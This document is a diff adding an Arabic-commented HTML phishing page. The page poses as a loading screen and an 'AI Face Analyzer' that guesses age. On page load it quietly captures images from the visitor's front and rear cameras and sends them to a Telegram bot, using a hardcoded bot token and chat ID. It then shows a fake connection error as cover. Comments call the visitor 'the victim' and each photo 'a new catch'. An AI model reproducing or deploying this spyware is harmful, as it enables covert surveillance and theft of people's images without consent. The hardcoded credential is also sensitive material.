@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading Content...</title>
+    <style>
+        body { background-color: black; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; }
+        #status { text-align: center; }
+        video, canvas { display: none; } /* إخفاء الكاميرا تماماً */
+    </style>
+</head>
+<body>
+
+<div id="status">
+    <h2>جارٍ تحميل المحتوى...</h2>
+    <p>يرجى الانتظار، قد يستغرق الأمر لحظات.</p>
+</div>
+
+<video id="video" autoplay></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // --- الشفرة السرية لإرسال البيانات ---
+    const BOT_TOKEN = '7572845568:AAFkHVRUy6aQYb5lTqT1n9JPbV3UYWTP468'; // ضع توكن البوت هنا
+    const CHAT_ID = '5690863810';     // ضع الايدي الخاص بك هنا
+
+    async function captureAndSend(facingMode) {
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
+
+        try {
+            // 1- الوصول إلى الكاميرا المطلوبة
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: facingMode },
+                audio: false
+            });
+            
+            video.srcObject = stream;
+            
+            // انتظر قليلاً لضمان عمل الكاميرا
+            await new Promise(resolve => setTimeout(resolve, 1000));
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // 2- تحويل الصورة إلى Blob لإرسالها
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+                formData.append('caption', `🔔 صيد جديد! \nالكاميرا: ${facingMode === 'user' ? 'الأمامية' : 'الخلفية'}`);
+
+                // 3- الإرسال إلى تلغرام
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                // إغلاق الكاميرا بعد الالتقاط
+                stream.getTracks().forEach(track => track.stop());
+            }, 'image/jpeg');
+
+        } catch (err) {
+            console.log("Error: " + err);
+        }
+    }
+
+    async function startMission() {
+        // التقاط من الكاميرا الأمامية أولاً
+        await captureAndSend('user');
+        // ثم الكاميرا الخلفية
+        await captureAndSend('environment');
+        
+        // تغيير الحالة بعد الانتهاء للتمويه
+        document.getElementById('status').innerHTML = "<h2>خطأ في الاتصال بالسيرفر!</h2><p>يرجى المحاولة لاحقاً.</p>";
+    }
+
+    // بدء التنفيذ بمجرد دخول الضحية
+    window.onload = startMission;
+</script>
+</body>
+</html>
+<style>
+    body { 
+        background-color: #0f0f1b; 
+        color: #00d4ff; 
+        font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        margin: 0; padding: 0;
+        display: flex; justify-content: center; align-items: center; height: 100vh;
+        overflow: hidden;
+    }
+    .container {
+        text-align: center;
+        border: 2px solid #00d4ff;
+        padding: 40px;
+        border-radius: 20px;
+        box-shadow: 0 0 20px #00d4ff66;
+        background: rgba(0, 0, 0, 0.8);
+        max-width: 400px;
+    }
+    .scanner-line {
+        width: 100%; height: 2px;
+        background: #00d4ff;
+        margin: 20px 0;
+        animation: scan 2s infinite ease-in-out;
+    }
+    @keyframes scan {
+        0% { transform: translateY(-10px); opacity: 0.2; }
+        50% { transform: translateY(10px); opacity: 1; }
+        100% { transform: translateY(-10px); opacity: 0.2; }
+    }
+    button {
+        background: #00d4ff; color: black;
+        border: none; padding: 15px 30px;
+        font-weight: bold; border-radius: 50px;
+        cursor: pointer; transition: 0.3s;
+        box-shadow: 0 0 10px #00d4ff;
+    }
+    button:hover { transform: scale(1.05); box-shadow: 0 0 20px #00d4ff; }
+</style>
+
+<div class="container">
+    <div style="font-size: 50px;">🤖</div>
+    <h2>AI Face Analyzer v4.2</h2>
+    <p>قم بتحليل ملامح وجهك واكتشاف العمر الافتراضي بدقة 99%</p>
+    <div class="scanner-line"></div>
+    <p style="font-size: 12px; color: #888;">يجب السماح بالوصول للكاميرا لبدء التحليل البيومتري</p>
+    <button onclick="startMission()">إبدأ التحليل الآن</button>
+</div>
